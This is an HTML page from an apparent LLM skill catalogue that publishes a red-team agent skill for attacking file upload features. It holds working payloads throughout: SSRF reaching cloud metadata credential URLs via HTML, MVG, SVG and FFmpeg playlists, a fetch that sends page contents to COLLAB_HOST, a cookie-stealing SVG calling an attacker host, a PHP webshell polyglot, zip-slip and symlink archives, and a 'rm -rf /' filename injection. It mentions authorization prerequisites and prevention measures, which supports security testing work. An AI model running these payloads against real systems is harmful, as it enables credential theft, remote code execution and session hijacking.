@@ -1,0 +1,147 @@
+<!doctype html>
+<html lang="zh-CN" data-type="software">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1, maximum-scale=5, user-scalable=yes, viewport-fit=cover">
+<meta name="description" content="Hunt file upload bugs — RCE via webshell, XSS via SVG/HTML, SSRF via XXE in DOCX, path traversal via filename. Bypass tables (10 techniques): double extension (shell.php.jpg if server checks last ext only), magic bytes s">
+<meta name="theme-color" content="#f8fafb">
+<meta name="page-type" content="software">
+<meta name="site-kind" content="software">
+<title>Set once per engagement; every step below uses these. · 大模型技能合集</title>
+<link rel="stylesheet" href="../../assets/styles.css?v=9c14ac647d46">
+<link rel="icon" href="../../assets/favicon.png" type="image/png">
+<script defer src="../../assets/app.js?v=c4c67a4ad2ea"></script>
+</head>
+<body data-page="">
+<a class="skip" href="#main">跳到主要内容</a>
+<header class="topbar"><div class="wrap header-inner">
+<a class="brand" href="../../"><span class="logo" aria-hidden="true"><i></i></span>大模型技能合集</a>
+<nav class="site-nav" aria-label="主导航"><a href="../../">本周精选</a><a href="../../catalog/">技能库</a><a href="../../guide/">使用方法</a></nav>
+</div></header>
+<main id="main"><p id="copy-status" class="sr-only" aria-live="polite"></p>
+<div class="wrap narrow content-page">
+<a class="back" href="../../catalog/?repo=uphiago%2Frecon-skills">浏览同仓库技能</a>
+<section class="detail-head">
+<h1>Set once per engagement; every step below uses these.</h1>
+<p class="lede">Hunt file upload bugs — RCE via webshell, XSS via SVG/HTML, SSRF via XXE in DOCX, path traversal via filename. Bypass tables (10 techniques): double extension (shell.php.jpg if server checks last ext only), magic bytes s</p>
+
+<div class="detail-actions"><button class="button button-primary" type="button" data-copy-skill-url="https://jiarus.github.io/llm-skill-room/skills/github-hunt-file-upload-1ecc12ce36/" data-copy-success="已复制安装说明和技能地址，可粘贴给豆包或任意 AI。">复制给 AI</button><a class="button button-outline" download href="../../downloads/github-hunt-file-upload-1ecc12ce36-fd7e2e8105e8.zip">下载技能包</a><button class="copy-link" type="button" data-copy-skill-url="https://github.com/uphiago/recon-skills/blob/fd7e2e8105e8c83c5a3820bfd67082a754a69ac0/redteam/hunt-file-upload/SKILL.md" data-copy-success="已复制安装说明和技能地址，可粘贴给豆包或任意 AI。">复制 GitHub 原文指令</button></div>
+
+</section>
+<section class="panel detail-trend"><div class="pick-chart star-chart-detail" data-star-history="uphiago/recon-skills" data-star-count="1414" data-chart-mode="detail">
+<header class="star-chart-head"><div><h2>星标增长趋势</h2><p data-period-growth>近 30 周累计新增 Star</p></div><p class="star-chart-current"><span>当前 Star</span><strong data-current-stars>1,414</strong></p></header><svg viewBox="0 0 760 300" role="img" aria-label="uphiago/recon-skills GitHub 星标增长曲线">
+<defs><linearGradient id="star-area-f171b433" x1="0" y1="0" x2="0" y2="1"><stop offset="0%" stop-color="#4d9285" stop-opacity=".22"/><stop offset="100%" stop-color="#4d9285" stop-opacity="0"/></linearGradient></defs>
+<path class="pick-chart-track" d="M78 238H742"/>
+</svg></div></section>
+<section class="panel skill-docs" aria-labelledby="skill-docs-title">
+<header><div><p class="eyebrow">原作者说明</p><h2 id="skill-docs-title">技能详细说明</h2></div><a href="https://github.com/uphiago/recon-skills/blob/fd7e2e8105e8c83c5a3820bfd67082a754a69ac0/redteam/hunt-file-upload/SKILL.md" target="_blank" rel="noopener">查看作者原文 ↗</a></header>
+<div class="skill-doc-body"><h4>When to Use</h4><ul><li>Testing file upload features, avatar/attachment endpoints, import/export functions, XML/DOCX/ZIP processors.</li></ul><h4>Prerequisites</h4><ul><li>Explicit authorization, target boundaries, and rate limits for the target.</li><li>Tooling: <code>curl</code>, <code>python3</code>.</li><li>A writable evidence directory: <code>export OUTPUT_DIR=&quot;${OUTPUT_DIR:-./output}&quot; &amp;&amp; mkdir -p &quot;$OUTPUT_DIR&quot;</code>.</li><li>For any state-changing step (writes, uploads, credential attempts), obtain explicit confirmation immediately before the command.</li></ul><h4>How to Run</h4><pre><code class="language-bash"># Set once per engagement; every step below uses these.
+TARGET=&quot;example.com&quot;   # or the engagement target
+export OUTPUT_DIR=&quot;${OUTPUT_DIR:-./output}&quot;
+
+# Target: invoice generators, report exporters, screenshot services
+# Inject HTML that causes headless Chrome to fetch internal resources
+
+# SSRF via CSS import
+PAYLOAD=&#x27;&lt;html&gt;&lt;head&gt;&lt;style&gt;@import url(&quot;http://169.254.169.254/latest/meta-data/&quot;);&lt;/style&gt;&lt;/head&gt;&lt;body&gt;test&lt;/body&gt;&lt;/html&gt;&#x27;
+
+# SSRF via HTML iframe
+PAYLOAD=&#x27;&lt;html&gt;&lt;body&gt;&lt;iframe src=&quot;http://169.254.169.254/latest/meta-data/iam/security-credentials/&quot; width=&quot;1000&quot; height=&quot;1000&quot;&gt;&lt;/iframe&gt;&lt;/body&gt;&lt;/html&gt;&#x27;
+
+# Local file read
+PAYLOAD=&#x27;&lt;html&gt;&lt;body&gt;&lt;iframe src=&quot;file:///etc/passwd&quot; width=&quot;1000&quot; height=&quot;1000&quot;&gt;&lt;/iframe&gt;&lt;/body&gt;&lt;/html&gt;&#x27;
+
+# JavaScript execution (if sandbox not enforced)
+export PAYLOAD=&#x27;&lt;html&gt;&lt;body&gt;&lt;script&gt;fetch(&quot;http://COLLAB_HOST/chrome-rce?d=&quot;+encodeURIComponent(document.documentElement.innerHTML))&lt;/script&gt;&lt;/body&gt;&lt;/html&gt;&#x27;
+
+# Test: submit HTML to any /generate-pdf, /export, /screenshot, /report endpoint
+curl --max-time 30 --connect-timeout 10 -s -X POST &quot;https://$TARGET/api/generate-pdf&quot; \
+  -H &quot;Content-Type: application/json&quot; \
+  -d &quot;$(python3 -c &#x27;import json,os; print(json.dumps({&quot;html&quot;: os.environ[&quot;PAYLOAD&quot;]}))&#x27;)&quot;</code></pre><h4>Procedure</h4><p>The phases below are the procedure. Keep each probe bounded (<code>--max-time</code>), record evidence beneath <code>OUTPUT_DIR</code>, and stop at the stop-conditions listed in Pitfalls.</p><h4>Content-Type &amp; Extension Bypass</h4><h5>Content-Type Bypass</h5><pre><code>filename=shell.php, Content-Type: image/jpeg  → server trusts Content-Type
+filename=shell.phtml, shell.pHp, shell.php5   → extension variants</code></pre><h5>File Upload Bypass Techniques (10 techniques)</h5><div class="markdown-table-wrap"><table><thead><tr><th scope="col" style="text-align:left">Attack</th><th scope="col" style="text-align:left">How</th><th scope="col" style="text-align:left">Prevention</th></tr></thead><tbody><tr><td style="text-align:left">Extension bypass</td><td style="text-align:left"><code>shell.php.jpg</code>, <code>shell.pHp</code>, <code>shell.php5</code></td><td style="text-align:left">Allowlist + extract final extension</td></tr><tr><td style="text-align:left">Null byte</td><td style="text-align:left"><code>shell.php%00.jpg</code></td><td style="text-align:left">Sanitize null bytes</td></tr><tr><td style="text-align:left">Double extension</td><td style="text-align:left"><code>shell.jpg.php</code></td><td style="text-align:left">Only allow single extension</td></tr><tr><td style="text-align:left">MIME spoof</td><td style="text-align:left">Content-Type: image/jpeg with .php body</td><td style="text-align:left">Validate magic bytes, not MIME header</td></tr><tr><td style="text-align:left">Magic bytes prefix</td><td style="text-align:left">Prepend <code>GIF89a;</code> to PHP code</td><td style="text-align:left">Parse whole file, not just header</td></tr><tr><td style="text-align:left">Polyglot</td><td style="text-align:left">Valid as JPEG and PHP</td><td style="text-align:left">Process as image lib, reject if invalid</td></tr><tr><td style="text-align:left">SVG JavaScript</td><td style="text-align:left"><code>&lt;svg onload=&quot;...&quot;&gt;</code></td><td style="text-align:left">Sanitize SVG or disallow entirely</td></tr><tr><td style="text-align:left">XXE in DOCX</td><td style="text-align:left">Malicious XML in Office ZIP</td><td style="text-align:left">Disable external entities</td></tr><tr><td style="text-align:left">ZIP slip</td><td style="text-align:left"><code>../../../etc/passwd</code> in archive</td><td style="text-align:left">Validate extracted paths</td></tr><tr><td style="text-align:left">Filename injection</td><td style="text-align:left"><code>; rm -rf /</code> in filename</td><td style="text-align:left">Sanitize + use UUID names</td></tr></tbody></table></div><h5>Magic Bytes Reference</h5><div class="markdown-table-wrap"><table><thead><tr><th scope="col" style="text-align:left">Type</th><th scope="col" style="text-align:left">Hex</th></tr></thead><tbody><tr><td style="text-align:left">JPEG</td><td style="text-align:left"><code>FF D8 FF</code></td></tr><tr><td style="text-align:left">PNG</td><td style="text-align:left"><code>89 50 4E 47 0D 0A 1A 0A</code></td></tr><tr><td style="text-align:left">GIF</td><td style="text-align:left"><code>47 49 46 38</code></td></tr><tr><td style="text-align:left">PDF</td><td style="text-align:left"><code>25 50 44 46</code></td></tr><tr><td style="text-align:left">ZIP/DOCX/XLSX</td><td style="text-align:left"><code>50 4B 03 04</code></td></tr></tbody></table></div><h5>Stored XSS via SVG</h5><pre><code class="language-xml">&lt;?xml version=&quot;1.0&quot;?&gt;
+&lt;svg xmlns=&quot;http://www.w3.org/2000/svg&quot;&gt;
+  &lt;script&gt;alert(document.domain)&lt;/script&gt;
+&lt;/svg&gt;</code></pre><hr><h4>ImageMagick / FFmpeg Exploitation</h4><h5>ImageMagick SSRF / File Read (ImageTragick family + modern variants)</h5><pre><code class="language-bash"># Upload this as a .mvg or rename to .jpg/.png (magic bytes bypass)
+# MVG SSRF payload — fetches internal URL during processing
+cat &gt; /tmp/ssrf.mvg &lt;&lt; &#x27;EOF&#x27;
+push graphic-context
+viewbox 0 0 640 480
+fill &#x27;url(http://169.254.169.254/latest/meta-data/iam/security-credentials/)&#x27;
+pop graphic-context
+EOF
+
+# SVG SSRF (ImageMagick processes SVG remotely)
+cat &gt; /tmp/ssrf.svg &lt;&lt; &#x27;EOF&#x27;
+&lt;?xml version=&quot;1.0&quot;?&gt;
+&lt;!DOCTYPE test [&lt;!ENTITY xxe SYSTEM &quot;http://169.254.169.254/latest/meta-data/&quot;&gt;]&gt;
+&lt;svg xmlns=&quot;http://www.w3.org/2000/svg&quot; xmlns:xlink=&quot;http://www.w3.org/1999/xlink&quot;&gt;
+  &lt;image xlink:href=&quot;http://COLLAB_HOST/imagemagick-ssrf&quot; width=&quot;200&quot; height=&quot;200&quot;/&gt;
+&lt;/svg&gt;
+EOF
+
+# WebP/AVIF processing bugs (modern surface — CVE-2023-4863)
+# Upload a crafted WebP file targeting libwebp heap overflow
+# Use: https://github.com/mistymntncop/CVE-2023-4863 PoC</code></pre><h5>FFmpeg SSRF via HLS Playlist</h5><pre><code class="language-bash"># FFmpeg processes m3u8 playlists and fetches referenced segments
+cat &gt; /tmp/ssrf.m3u8 &lt;&lt; &#x27;EOF&#x27;
+#EXTM3U
+#EXT-X-MEDIA-SEQUENCE:0
+#EXTINF:10.0,
+http://169.254.169.254/latest/meta-data/iam/security-credentials/
+#EXT-X-ENDLIST
+EOF
+
+# Also works with concat demuxer
+cat &gt; /tmp/concat.txt &lt;&lt; &#x27;EOF&#x27;
+ffconcat version 1.0
+file &#x27;http://COLLAB_HOST/ffmpeg-ssrf&#x27;
+EOF
+
+# Test: upload .m3u8 or video file to any video processing endpoint</code></pre><hr><h4>Headless Chrome / PDF Generator SSRF</h4><h5>HTML → PDF Converter Attacks</h5><pre><code class="language-bash"># Target: invoice generators, report exporters, screenshot services
+# Inject HTML that causes headless Chrome to fetch internal resources
+
+# SSRF via CSS import
+PAYLOAD=&#x27;&lt;html&gt;&lt;head&gt;&lt;style&gt;@import url(&quot;http://169.254.169.254/latest/meta-data/&quot;);&lt;/style&gt;&lt;/head&gt;&lt;body&gt;test&lt;/body&gt;&lt;/html&gt;&#x27;
+
+# SSRF via HTML iframe
+PAYLOAD=&#x27;&lt;html&gt;&lt;body&gt;&lt;iframe src=&quot;http://169.254.169.254/latest/meta-data/iam/security-credentials/&quot; width=&quot;1000&quot; height=&quot;1000&quot;&gt;&lt;/iframe&gt;&lt;/body&gt;&lt;/html&gt;&#x27;
+
+# Local file read
+PAYLOAD=&#x27;&lt;html&gt;&lt;body&gt;&lt;iframe src=&quot;file:///etc/passwd&quot; width=&quot;1000&quot; height=&quot;1000&quot;&gt;&lt;/iframe&gt;&lt;/body&gt;&lt;/html&gt;&#x27;
+
+# JavaScript execution (if sandbox not enforced)
+export PAYLOAD=&#x27;&lt;html&gt;&lt;body&gt;&lt;script&gt;fetch(&quot;http://COLLAB_HOST/chrome-rce?d=&quot;+encodeURIComponent(document.documentElement.innerHTML))&lt;/script&gt;&lt;/body&gt;&lt;/html&gt;&#x27;
+
+# Test: submit HTML to any /generate-pdf, /export, /screenshot, /report endpoint
+curl --max-time 30 --connect-timeout 10 -s -X POST &quot;https://$TARGET/api/generate-pdf&quot; \
+  -H &quot;Content-Type: application/json&quot; \
+  -d &quot;$(python3 -c &#x27;import json,os; print(json.dumps({&quot;html&quot;: os.environ[&quot;PAYLOAD&quot;]}))&#x27;)&quot;</code></pre><hr><h4>Archive Extraction Attacks (Zip Slip / Symlink)</h4><pre><code class="language-bash"># Zip Slip — path traversal via archive filenames
+pip3 install evilarc
+python3 evilarc.py shell.php -o unix -p &quot;../../../var/www/html/&quot; -d 5 -f /tmp/zipslip.zip
+
+# Symlink attack — archive contains symlink to sensitive file
+mkdir -p /tmp/sym_attack
+ln -s /etc/passwd /tmp/sym_attack/innocent.txt
+zip -ry /tmp/symlink.zip /tmp/sym_attack/
+
+# TAR symlink attack
+tar --create --file=/tmp/symlink.tar --dereference /tmp/sym_attack/
+
+# Test: upload to any /import, /extract, /unzip endpoint
+curl --max-time 30 --connect-timeout 10 -s -X POST &quot;https://$TARGET/api/import&quot; \
+  -F &quot;file=@/tmp/zipslip.zip&quot;</code></pre><hr><h4>Pitfalls</h4><ul><li><strong>Upload without execution</strong> — uploading a <code>.php</code> file to a directory that serves it as text/plain is not RCE. Need code execution, not just file storage.</li><li><strong>SVG XSS without same-origin rendering</strong> — SVG uploaded to a different origin may not execute scripts due to CSP or same-origin policy. Test in the actual rendering context.</li><li><strong>Extension blacklist bypass without server-side validation</strong> — bypassing client-side extension check proves nothing. Always test server-side acceptance.</li><li><strong>Content-Type spoofing</strong> — changing Content-Type header doesn&#x27;t change how the server processes the file. Need to confirm server-side MIME confusion.</li><li><strong>Path traversal in filename</strong> — <code>../../../etc/passwd</code> in filename is path traversal, not upload exploit. Distinguish the two.</li></ul><hr><h4>Verification</h4><ul><li>Every promoted finding states the expected behavior, the observed response, and the negative control that rules out a false positive.</li><li>Impact is demonstrated with the minimum state change necessary; a status code, banner, or scanner label alone is not a finding.</li><li>Requests, responses, UTC timestamps, and tool versions are recorded beneath <code>${OUTPUT_DIR:-./output}</code> so a reviewer can reproduce the claim.</li></ul><hr><h4>Related Skills &amp; Chains</h4><ul><li><strong><code>hunt-rce</code></strong> — File upload is the most common path to RCE on classic PHP/JSP/ASPX stacks once you find a directly-served upload directory or a deserializer-fed processor. Chain primitive: polyglot <code>GIF89a;&lt;?php system($_GET[&#x27;c&#x27;]);?&gt;</code> bypasses magic-byte check + <code>.phtml</code> extension bypasses allowlist → <code>GET /uploads/shell.phtml?c=id</code> → RCE; or PHP <code>phar://</code> upload to a sink calling <code>file_exists()</code> on the attacker-controlled path → PHP object deserialization → RCE.</li><li><strong><code>hunt-xxe</code></strong> — Office formats (DOCX/XLSX/PPTX), SVGs, and SOAP attachments are XML inside a ZIP — every upload-and-parse feature is a latent XXE candidate. Chain primitive: upload DOCX whose <code>[Content_Types].xml</code> or <code>word/document.xml</code> includes a parameter-entity DTD pointing at attacker-controlled DTD → blind XXE OOB file read → exfil <code>/etc/passwd</code> or <code>web.config</code> via the document parser.</li><li><strong><code>hunt-xss</code></strong> — SVGs, HTML files, and PDFs uploaded then served on the same origin are stored-XSS factories. Chain primitive: upload SVG with <code>&lt;script&gt;fetch(&#x27;//attacker/?&#x27;+document.cookie)&lt;/script&gt;</code> → victim views attachment at <code>app.target.com/uploads/x.svg</code> (same origin, not sandboxed) → cookie theft → ATO via session hijack.</li><li><strong><code>hunt-ssrf</code></strong> — Image-processing libraries (ImageMagick, ffmpeg) fetch remote URLs from inside the uploaded file. Chain primitive: upload an SVG/MVG with <code>&lt;image xlink:href=&quot;http://169.254.169.254/latest/meta-data/iam/security-credentials/&quot;&gt;</code> or ffmpeg <code>concat:http://internal/...</code> → SSRF to AWS IMDS → cloud creds; the ImageTragick CVE-2016-3714 family is still alive on legacy farms.</li><li><strong><code>security-arsenal</code></strong> — Reach for the file-upload bypass tree: 10-row extension/MIME/magic-byte bypass table (double-ext, null-byte, case variants, <code>.phtml</code>/<code>.phar</code>/<code>.php5</code>/<code>.pht</code>, <code>.htaccess</code> upload to re-enable handlers, <code>web.config</code> upload on IIS), SVG/MVG/SVGZ payloads, DOCX-XXE templates, ZIP-slip path traversal in archives, polyglot generators.</li><li><strong><code>triage-validation</code></strong> — Apply the Reproducibility Gate. A file successfully uploaded but never served, never executed, never parsed by anything is not a finding — it&#x27;s a write-only blob. Critical RCE requires the actual <code>whoami</code> round-trip from the uploaded shell; stored XSS requires the popup firing in a victim browser, not just the file existing on disk.</li></ul><h5>Phase X — Processing Race &amp; CDN Cache Poisoning</h5><p>Processing race: upload benign file → processor validates OK → attacker overwrites with malicious file before serving. CDN cache poisoning via upload headers: force <code>Cache-Control: public, max-age=31536000</code> + <code>Content-Type: text/html</code> on an uploaded image. Zip Slip: create archive with <code>../../../var/www/html/shell.php</code> path traversal entry.</p></div>
+</section>
+<details class="panel source-panel" id="skill-source">
+<summary>技能来源</summary>
+<dl class="metadata"><dt>来源仓库</dt><dd><a href="https://github.com/uphiago/recon-skills/tree/fd7e2e8105e8c83c5a3820bfd67082a754a69ac0/redteam/hunt-file-upload">uphiago/recon-skills</a></dd>
+<dt>技能名称</dt><dd><code>hunt-file-upload</code></dd>
+<dt>源版本</dt><dd><code>fd7e2e8105e8</code></dd>
+<dt>许可</dt><dd>MIT</dd></dl>
+<details><summary>查看文件校验值</summary><code class="checksum">SHA-256 dbd210db6630747b0b4f5fa20a2ab5e912d6451c16a938a2c9c8fb07b7cd5189</code></details>
+</details></div></main>
+<footer class="footer"><div class="wrap footer-inner">
+<span>大模型技能合集</span>
+<div class="footer-links"><a href="../../trending/">热门榜</a><a href="https://github.com/jiarus/llm-skill-room">源码</a></div>
+</div></footer>
+
+
+</body></html>
